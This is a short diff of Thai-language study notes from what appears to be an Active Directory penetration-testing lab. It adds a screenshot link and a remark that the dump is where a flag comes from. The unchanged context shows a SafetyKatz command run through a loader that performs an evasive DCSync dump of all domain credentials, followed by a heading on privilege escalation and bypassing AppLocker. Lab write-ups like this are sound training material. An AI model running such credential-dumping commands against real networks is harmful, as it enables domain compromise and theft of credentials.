@@ -65,6 +65,9 @@ Dump ทั้งหมดเลย
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /all /csv" "exit"
 ```
+![[Pasted image 20260824230621.png]]
+
+เป็นที่มาของ Flag
 
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
